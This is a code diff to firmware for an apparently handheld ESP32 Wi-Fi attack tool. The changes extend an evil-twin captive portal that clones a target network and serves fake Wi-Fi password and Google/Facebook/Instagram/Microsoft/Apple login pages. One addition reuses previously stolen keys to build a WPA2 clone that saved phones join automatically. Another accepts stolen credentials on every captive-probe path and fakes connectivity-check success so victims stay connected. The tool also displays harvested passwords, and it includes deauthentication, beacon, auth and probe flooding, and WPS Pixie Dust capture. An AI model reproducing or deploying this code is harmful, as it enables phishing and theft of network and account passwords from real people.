@@ -953,6 +953,9 @@ void beaconTest(UI &ui) {
   uint32_t lastDraw = 0;
   uint8_t src[6] = {0x02, 0x00, 0x00, 0xA0, 0x00, 0x01};
   uint8_t frame[128];
+  int bch = 0;
+  int burst = 0;
+  uint8_t hopIdx = 0;
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
@@ -993,9 +996,6 @@ void beaconTest(UI &ui) {
     // Hold one channel for a burst instead of retuning per frame. The radio
     // needs a few hundred microseconds to settle after a channel change, so
     // batching eight frames per hop roughly triples the usable airtime.
-    static int bch = 0;
-    static int burst = 0;
-    static uint8_t hopIdx = 0;
     if (burst == 0) {
       hopIdx = (uint8_t)((hopIdx + 1) % 13);
       bch = 1 + hopIdx;
@@ -1137,12 +1137,11 @@ button:active{transform:translateY(1px)}
 color:#a3182f;font-size:12px;display:%ERRSTYLE%}
 .foot{margin-top:20px;color:#8198ab;font-size:10px;text-align:center;letter-spacing:.08em}
 </style></head><body>
-%PANEL%
 <div class="card">
 <div class="brand"><div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div><h1>Wi-Fi password required</h1></div>
 <div class="sub">Enter the password for <b>%SSID%</b> to continue on this device.</div>
 <div class="ar">%ARABIC%</div>
-<form method="POST" action="/login">
+<form method="POST" action="http://192.168.4.1/login">
 <label for="p">Wi-Fi password</label>
 <input id="p" name="pass" type="password" placeholder="Enter network password" autocomplete="current-password" autofocus>
 <div class="row"><input type="checkbox" onclick="var p=document.getElementById('p');p.type=this.checked?'text':'password'"> Show password</div>
@@ -1173,7 +1172,6 @@ border-radius:8px;background:#f6fafd;margin-bottom:9px;font-size:13px}
 .v{font-weight:700;color:#17364f;word-break:break-all;text-align:right;max-width:65%}
 .foot{margin-top:18px;color:#8198ab;font-size:10px;text-align:center;letter-spacing:.08em}
 </style></head><body>
-%PANEL%
 <div class="card">
 <div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div>
 <h1>Connected</h1>
@@ -1188,16 +1186,28 @@ border-radius:8px;background:#f6fafd;margin-bottom:9px;font-size:13px}
 // sees what has already been collected.
 static const char PANEL_HTML[] PROGMEM = R"HTML(
 <style>
-#capp{position:fixed;right:0;top:0;bottom:0;width:250px;background:#07141c;border-left:1px solid #16384a;
-color:#7fe7c4;font:11px/1.55 ui-monospace,Menlo,Consolas,monospace;padding:14px 12px;overflow:auto;z-index:99}
-#capp .hd{font-size:10px;letter-spacing:.18em;color:#3f7d92;margin-bottom:10px}
+#capp{position:fixed;left:0;right:0;bottom:0;max-height:46vh;background:#07141c;
+border-top:1px solid #16384a;color:#7fe7c4;font:11px/1.5 ui-monospace,Menlo,Consolas,monospace;
+z-index:99;transform:translateY(calc(100% - 40px));transition:transform .22s ease;overflow:hidden;
+box-shadow:0 -8px 24px rgba(0,0,0,.45)}
+#capp.open{transform:none}
+#capp .hd{height:40px;display:flex;align-items:center;gap:10px;padding:0 14px;cursor:pointer;
+letter-spacing:.16em;font-size:10px;color:#3f7d92;border-bottom:1px solid #102a36}
+#capp .hd b{color:#7fe7c4;font-size:12px}
+#capp .hd .tg{margin-left:auto;color:#ffcf6b;letter-spacing:.1em}
+#capp .bd{max-height:calc(46vh - 40px);overflow:auto;padding:6px 14px 14px}
 #capp .row{border-bottom:1px solid #102a36;padding:6px 0}
 #capp b{display:block;color:#bff5e2;font-weight:600;word-break:break-all}
 #capp span{color:#ffcf6b;word-break:break-all}
-#capp i{color:#2d5a6b}
-@media(max-width:700px){#capp{position:static;width:auto;border-left:0;border-top:1px solid #16384a}}
+#capp i{color:#2d5a6b;font-style:normal}
+@media(min-width:1100px){#capp{left:auto;top:0;bottom:0;width:250px;max-height:none;
+border-top:0;border-left:1px solid #16384a;transform:none;box-shadow:none}
+#capp .hd{cursor:default}#capp .hd .tg{display:none}
+#capp .bd{max-height:none;height:calc(100% - 40px)}}
 </style>
-<aside id="capp"><div class="hd">CAPTURED <span id="capn">0</span></div><div id="capl"><i>listening</i></div></aside>
+<aside id="capp"><div class="hd" onclick="this.parentNode.classList.toggle('open')">
+CAPTURED <b id="capn">0</b><span class="tg">TAP</span></div>
+<div class="bd" id="capl"><i>listening</i></div></aside>
 <script>
 function esc(s){return String(s).replace(/[&<>"]/g,function(c){return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]})}
 function pollCap(){
@@ -1520,6 +1530,28 @@ a{color:#1a56b3;text-decoration:none}
 </div></div>
 </body></html>)HTML";
 
+// Last key recorded for this SSID, if any. A secured clone lets a phone that
+// still holds a saved WPA2 profile join instead of failing the handshake and
+// silently returning to the real access point.
+static String knownKeyFor(const String &ssid) {
+  Preferences p;
+  if (!p.begin("cydsavedLogins", true)) return String();
+  String log = p.getString("log", "");
+  p.end();
+  String want = ssid + " | ";
+  int start = 0;
+  String found;
+  while (start < (int)log.length()) {
+    int nl = log.indexOf('\n', start);
+    if (nl < 0) nl = (int)log.length();
+    String line = log.substring(start, nl);
+    if (line.startsWith(want)) found = line.substring(want.length());
+    start = nl + 1;
+  }
+  found.trim();
+  return found;
+}
+
 void portalTest(UI &ui) {
   Net nets[24];
   TFT_eSPI &t = ui.tft();
@@ -1643,6 +1675,21 @@ void portalTest(UI &ui) {
     }
   }
 
+  String apPass;
+  if (mode != 2 && haveTarget) {
+    String known = knownKeyFor(target.ssid);
+    if (known.length() >= 8) {
+      String opts[2] = {String("WPA2 (") + known + ")", String("OPEN AP")};
+      const char *lbl[2] = {opts[0].c_str(), opts[1].c_str()};
+      int sec = ui.menu("CLONE AUTH", lbl, 2, true);
+      if (sec < 0) {
+        WiFi.mode(WIFI_OFF);
+        return;
+      }
+      if (sec == 0) apPass = known;
+    }
+  }
+
   static const char *provNames[] = {
       "GOOGLE", "INSTAGRAM", "FACEBOOK", "MICROSOFT", "APPLE", "EMAIL"};
   const char *provName = provNames[(prov >= 0 && prov < 6) ? prov : 0];
@@ -1680,7 +1727,9 @@ void portalTest(UI &ui) {
 
   IPAddress portalIp(192, 168, 4, 1);
   WiFi.softAPConfig(portalIp, portalIp, IPAddress(255, 255, 255, 0));
-  bool ok = WiFi.softAP(apSsid.c_str(), nullptr, channel, 0, 8);
+  bool ok = WiFi.softAP(apSsid.c_str(), apPass.length() ? apPass.c_str()
+                                                        : nullptr,
+                        channel, 0, 8);
   if (ok) {
     delay(3000);
     yield();
@@ -1709,6 +1758,20 @@ void portalTest(UI &ui) {
   lastPass = "";
   hits = 0;
 
+  // Session capture rail, newest first. Live only - nothing is replayed from
+  // NVS, so the screen never exposes keys from earlier sessions.
+  static String capSsid[4], capPass[4];
+  static int capCount;
+  capCount = 0;
+  auto noteCred = [&](const String &s, const String &p) {
+    for (int i = 3; i > 0; --i) {
+      capSsid[i] = capSsid[i - 1];
+      capPass[i] = capPass[i - 1];
+    }
+    capSsid[0] = s;
+    capPass[0] = p;
+    if (capCount < 4) capCount++;
+  };
   struct Visitor {
     uint32_t ip;
     uint8_t os;
@@ -1719,7 +1782,9 @@ void portalTest(UI &ui) {
   visitorCount = 0;
   memset(visitors, 0, sizeof(visitors));
 
+  volatile uint16_t reqs = 0;
   auto noteVisitor = [&]() {
+    reqs++;
     IPAddress ip = server.client().remoteIP();
     String ua = server.header("User-Agent");
     uint8_t os = 0;
@@ -1756,7 +1821,6 @@ void portalTest(UI &ui) {
 
   auto sendWifi = [&](bool bad) {
     String page = FPSTR(WIFI_PASS_HTML);
-    page.replace("%PANEL%", String(FPSTR(PANEL_HTML)));
     page.replace("%SSID%", escSsid);
     page.replace("%ARSTYLE%", arabicSsid ? "block" : "none");
     page.replace("%ARABIC%",
@@ -1770,7 +1834,6 @@ void portalTest(UI &ui) {
 
   auto sendCaptured = [&](const String &user, const String &pass) {
     String page = FPSTR(CAPTURE_HTML);
-    page.replace("%PANEL%", String(FPSTR(PANEL_HTML)));
     page.replace("%SSID%", escSsid);
     page.replace("%USER%", user.length() ? htmlEscape(user) : String("-"));
     page.replace("%PASS%", htmlEscape(pass));
@@ -1826,6 +1889,7 @@ void portalTest(UI &ui) {
       String capture = email + " / " + pass;
       lastPass = capture;
       hits++;
+      noteCred(String(provName) + ":" + shownSsid, capture);
       saveCred(String(provName) + ":" + shownSsid, capture);
       Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
       sendCaptured(email, pass);
@@ -1838,6 +1902,7 @@ void portalTest(UI &ui) {
       if (pass.length() == 0) pass = "(blank)";
       lastPass = pass;
       hits++;
+      noteCred(shownSsid, pass);
       saveCred(shownSsid, pass);
       Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
       sendCaptured("", pass);
@@ -1871,6 +1936,31 @@ void portalTest(UI &ui) {
   // may not be available" + nothing happens behaviour.
   auto captiveServe = [&]() {
     noteVisitor();
+    // After a key is recorded the phone must stop treating this network as
+    // unauthenticated, otherwise Android keeps re-opening the sheet and some
+    // builds report the join as a wrong password. Until then every probe
+    // keeps answering with the login page so the sheet stays up.
+    if (hits > 0) {
+      String path = server.uri();
+      if (path == "/generate_204" || path == "/gen_204") {
+        server.send(204, "text/plain", "");
+        return;
+      }
+      if (path == "/hotspot-detect.html" || path == "/library/test/success.html") {
+        server.send(200, "text/html",
+                    "<HTML><HEAD><TITLE>Success</TITLE></HEAD>"
+                    "<BODY>Success</BODY></HTML>");
+        return;
+      }
+      if (path == "/ncsi.txt") {
+        server.send(200, "text/plain", "Microsoft NCSI");
+        return;
+      }
+      if (path == "/connecttest.txt") {
+        server.send(200, "text/plain", "Microsoft Connect Test");
+        return;
+      }
+    }
     if (mode == 2) sendSocial(false);
     else sendWifi(false);
   };
@@ -1881,8 +1971,39 @@ void portalTest(UI &ui) {
     server.sendHeader("Connection", "close");
     server.send(302, "text/html", "<html><body>redirect</body></html>");
   };
+  // A captive sheet posts back to the probe host it is showing, so every
+  // captive path accepts the form too instead of only re-rendering the page.
+  auto captivePost = [&]() {
+    noteVisitor();
+    String pass = server.arg("pass");
+    if (pass.length() == 0) pass = server.arg("password");
+    if (pass.length() == 0) pass = server.arg("p");
+    String email = server.arg("email");
+    if (mode == 2 && (email.length() || pass.length())) {
+      if (email.length() == 0) email = "(blank)";
+      if (pass.length() == 0) pass = "(blank)";
+      String capture = email + " / " + pass;
+      lastPass = capture;
+      hits++;
+      noteCred(String(provName) + ":" + shownSsid, capture);
+      saveCred(String(provName) + ":" + shownSsid, capture);
+      Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
+      sendCaptured(email, pass);
+      return;
+    }
+    if (pass.length()) {
+      lastPass = pass;
+      hits++;
+      noteCred(shownSsid, pass);
+      saveCred(shownSsid, pass);
+      Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
+      sendCaptured("", pass);
+      return;
+    }
+    captiveServe();
+  };
   for (size_t i = 0; i < sizeof(captive) / sizeof(captive[0]); i++) {
-    server.on(captive[i], HTTP_ANY, captiveServe);
+    server.on(captive[i], HTTP_ANY, captivePost);
   }
 
   server.onNotFound(redirectPortal);
@@ -1962,71 +2083,91 @@ void portalTest(UI &ui) {
       t.fillRect(0, HEADER_H, W, H - HEADER_H - FOOTER_H, C_BG);
       t.setTextDatum(TL_DATUM);
 
+      // Left column: target, mode, kick state.
       t.setTextColor(C_MUTED, C_BG);
       t.drawString("SSID", 12, 38, 1);
       t.setTextColor(C_TEXT, C_BG);
       char sbuf[40];
-      ui.textFit(shownSsid.c_str(), sbuf, sizeof(sbuf), W - 24, 2);
-      t.drawString(sbuf, 12, 50, 2);
+      ui.textFit(shownSsid.c_str(), sbuf, sizeof(sbuf), 150, 2);
+      t.drawString(sbuf, 12, 48, 2);
 
       t.setTextColor(C_MUTED, C_BG);
-      t.drawString("MODE", 12, 76, 1);
+      t.drawString("MODE", 12, 70, 1);
       t.setTextColor(C_GREEN, C_BG);
-      t.drawString(modeName, 12, 88, 2);
+      ui.textFit(modeName, sbuf, sizeof(sbuf), 150, 2);
+      t.drawString(sbuf, 12, 80, 2);
 
-      if (doDeauth) {
-        t.setTextColor(C_MUTED, C_BG);
-        t.drawString("DISASSOC", 12, 112, 1);
-        t.setTextColor(kickQuiet ? C_AMBER : C_GREEN, C_BG);
-        t.drawString(kickQuiet ? "QUIET" : "KICKING", 12, 124, 2);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString(doDeauth || mode != 2 ? "DISASSOC" : "PROVIDER", 12, 102, 1);
+      t.setTextColor(doDeauth && kickQuiet ? C_AMBER : C_GREEN, C_BG);
+      const char *stateTxt = doDeauth ? (kickQuiet ? "QUIET" : "KICKING")
+                                      : (mode == 2 ? provName : "clone only");
+      ui.textFit(stateTxt, sbuf, sizeof(sbuf), 150, 2);
+      t.drawString(sbuf, 12, 112, 2);
 
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("JOINED", 12, 136, 1);
+      t.setTextColor(C_TEXT, C_BG);
+      char jb[8];
+      snprintf(jb, sizeof(jb), "%d", doDeauth ? joined : 0);
+      t.drawString(jb, 12, 146, 3);
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("REQ", 62, 136, 1);
+      t.setTextColor(reqs ? C_GREEN : C_MUTED, C_BG);
+      char rb[8];
+      snprintf(rb, sizeof(rb), "%u", (unsigned)reqs);
+      t.drawString(rb, 62, 146, 3);
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString(apPass.length() ? "WPA2" : "OPEN", 118, 136, 1);
+      t.setTextColor(apPass.length() ? C_GREEN : C_AMBER, C_BG);
+      t.drawString("AP", 118, 146, 3);
+
+      // Right rail: recorded keys, newest first.
+      t.drawFastVLine(170, 36, H - 36 - FOOTER_H - 4, C_GREEN_DIM);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("RECORDED", 178, 38, 1);
+      t.setTextColor(C_AMBER, C_BG);
+      char hbuf[8];
+      snprintf(hbuf, sizeof(hbuf), "%d", hits);
+      t.drawString(hbuf, 178, 46, 3);
+      if (capCount == 0) {
         t.setTextColor(C_MUTED, C_BG);
-        t.drawString("JOINED", 190, 112, 1);
-        t.setTextColor(C_TEXT, C_BG);
-        char jb[16];
-        snprintf(jb, sizeof(jb), "%d", joined);
-        t.drawString(jb, 190, 124, 3);
-      } else if (mode == 2) {
-        t.setTextColor(C_MUTED, C_BG);
-        t.drawString("PROVIDER", 12, 112, 1);
-        t.setTextColor(C_GREEN, C_BG);
-        t.drawString(provName, 12, 124, 2);
+        t.drawString("waiting", 178, 78, 1);
       } else {
-        t.setTextColor(C_MUTED, C_BG);
-        t.drawString("DISASSOC", 12, 112, 1);
-        t.setTextColor(C_TEXT, C_BG);
-        t.drawString("clone only", 12, 124, 2);
+        for (int i = 0; i < capCount && i < 4; i++) {
+          int ry = 78 + i * 29;
+          char b1[40], b2[40];
+          ui.textFit(capSsid[i].c_str(), b1, sizeof(b1), 128, 1);
+          ui.textFit(capPass[i].c_str(), b2, sizeof(b2), 128, 1);
+          t.setTextColor(C_TEXT, C_BG);
+          t.drawString(b1, 178, ry, 1);
+          t.setTextColor(C_AMBER, C_BG);
+          t.drawString(b2, 178, ry + 11, 1);
+        }
       }
 
-      t.setTextColor(C_MUTED, C_BG);
-      t.drawString("RECORDED", 12, 154, 1);
-      t.setTextColor(C_AMBER, C_BG);
-      char hbuf[20];
-      snprintf(hbuf, sizeof(hbuf), "%d", hits);
-      t.drawString(hbuf, 12, 166, 4);
-
+      // Bottom strip: live device or the last key.
       t.setTextColor(C_MUTED, C_BG);
       if (visitorCount > 0) {
-        t.drawString("DEVICES", 12, 190, 1);
-        for (int i = 0; i < visitorCount && i < 2; i++) {
-          static const char *osName[] = {"?", "ANDROID", "IOS", "WINDOWS",
-                                         "MAC", "LINUX"};
-          uint8_t *o = (uint8_t *)&visitors[i].ip;
-          uint8_t os = visitors[i].os < 6 ? visitors[i].os : 0;
-          bool live = (millis() - visitors[i].last) < 12000;
-          char vb[42];
-          snprintf(vb, sizeof(vb), "%u.%u.%u.%u %s %s", o[0], o[1], o[2], o[3],
-                   osName[os], live ? "JOINED" : "seen");
-          t.setTextColor(live ? C_GREEN : C_AMBER, C_BG);
-          t.drawString(vb, 12, 201 + i * 11, 1);
-        }
+        static const char *osName[] = {"?", "ANDROID", "IOS", "WINDOWS",
+                                       "MAC", "LINUX"};
+        uint8_t *o = (uint8_t *)&visitors[0].ip;
+        uint8_t os = visitors[0].os < 6 ? visitors[0].os : 0;
+        bool live = (millis() - visitors[0].last) < 12000;
+        char vb[44];
+        snprintf(vb, sizeof(vb), "%u.%u.%u.%u %s %s", o[0], o[1], o[2], o[3],
+                 osName[os], live ? "JOINED" : "seen");
+        t.setTextColor(live ? C_GREEN : C_AMBER, C_BG);
+        t.drawString(vb, 12, 204, 1);
       } else {
-        t.drawString("LAST", 12, 190, 1);
+        t.drawString("LAST", 12, 204, 1);
         t.setTextColor(C_TEXT, C_BG);
         char pbuf[56];
         ui.textFit(lastPass.length() ? lastPass.c_str() : "-", pbuf,
-                   sizeof(pbuf), W - 24, 1);
-        t.drawString(pbuf, 12, 202, 1);
+                   sizeof(pbuf), W - 60, 1);
+        t.drawString(pbuf, 46, 204, 1);
       }
 
       ui.footer("STOP=BOOT/TAP  ANDROID: OPEN 192.168.4.1");
@@ -2656,7 +2797,7 @@ void probeSniff(UI &ui) {
         t.setTextColor(C_AMBER, (i & 1) ? C_PANEL : C_BG);
         t.drawString(mac, 8, y + 6, 1);
         char ss[28];
-        ui.textFit(d.ssid[0] ? d.ssid : "<wild>", ss, sizeof(ss), W - 132, 1);
+        ui.textFit(d.ssid[0] ? d.ssid : "<wild>", ss, sizeof(ss), W - 156, 1);
         t.setTextColor(C_TEXT, (i & 1) ? C_PANEL : C_BG);
         t.drawString(ss, 124, y + 6, 1);
         t.setTextDatum(TR_DATUM);
@@ -2832,7 +2973,7 @@ void deauthIds(UI &ui) {
       t.drawString(line, 12, 80, 2);
 
       int n = total < 8 ? total : 8;
-      int top = 112;
+      int top = 104;
       for (int k = 0; k < n; k++) {
         int idx = (total - 1 - k) % 8;
         if (idx < 0) idx += 8;
@@ -3057,7 +3198,7 @@ void authLoad(UI &ui) {
       t.setTextColor(C_MUTED, C_BG);
       t.drawString("AUTH FRAMES", 12, 116, 1);
       t.setTextColor(C_AMBER, C_BG);
-      char fb[24];
+      char fb[32];
       snprintf(fb, sizeof(fb), "%lu", (unsigned long)sent);
       t.drawString(fb, 12, 128, 3);
       uint32_t secs = (millis() - start) / 1000;
@@ -3112,7 +3253,7 @@ void probeLoad(UI &ui) {
       t.setTextColor(C_MUTED, C_BG);
       t.drawString("PROBE REQUESTS", 12, 44, 1);
       t.setTextColor(C_AMBER, C_BG);
-      char fb[24];
+      char fb[32];
       snprintf(fb, sizeof(fb), "%lu", (unsigned long)sent);
       t.drawString(fb, 12, 56, 3);
       t.setTextColor(C_MUTED, C_BG);
@@ -3152,7 +3293,7 @@ struct PixieData {
 };
 PixieData gPixie;
 
-void pixieTake(uint8_t id, const uint8_t *val, int len) {
+void pixieTake(uint16_t id, const uint8_t *val, int len) {
   if (id == 0x103C && len > 0) {                 // registrar public key
     int c = len > 192 ? 192 : len;
     memcpy(gPixie.pk, val, c);
@@ -3185,6 +3326,7 @@ void IRAM_ATTR pixieCb(void *buf, wifi_promiscuous_pkt_type_t type) {
     return;
   const uint8_t *eap = llc + 8;
   if (eap[1] != 3) return;                       // EAP packet
+  if (len < hdr + 19) return;
   const uint8_t *wsc = eap + 4;
   if (wsc[0] != 0xFE || wsc[4] != 0x00 || wsc[5] != 0x37 || wsc[6] != 0x2A)
     return;
@@ -3202,7 +3344,7 @@ void IRAM_ATTR pixieCb(void *buf, wifi_promiscuous_pkt_type_t type) {
     const uint8_t *val = f + pos + 4;
     if (pos + 4 + alen > end) break;
     if (id == 0x1022 && alen >= 1) msg = val[0];
-    else pixieTake((uint8_t)id, val, alen);
+    else pixieTake((uint16_t)id, val, alen);
     pos += 4 + alen;
   }
   if (msg >= 4 && msg <= 11) {
